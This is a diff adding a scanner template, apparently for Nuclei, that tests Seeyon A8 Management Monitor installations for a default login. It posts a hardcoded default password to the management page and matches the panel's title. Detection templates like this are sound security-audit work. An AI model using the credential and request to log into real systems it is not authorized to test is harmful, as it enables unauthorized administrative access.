@@ -1,0 +1,32 @@
+id: seeyon-monitor-default-login
+info:
+  name: Seeyon A8 Management Monitor - Default Login
+  severity: high
+  tags:
+  - seeyon
+  - oa
+  - default-login
+  - vuln
+requests:
+- raw:
+  - 'POST /seeyon/management/index.jsp HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    password=WLCCYBD%40SEEYON
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <title>A8 Management Monitor</title>
+    - Connection Pooling
+  - type: status
+    status:
+    - 200
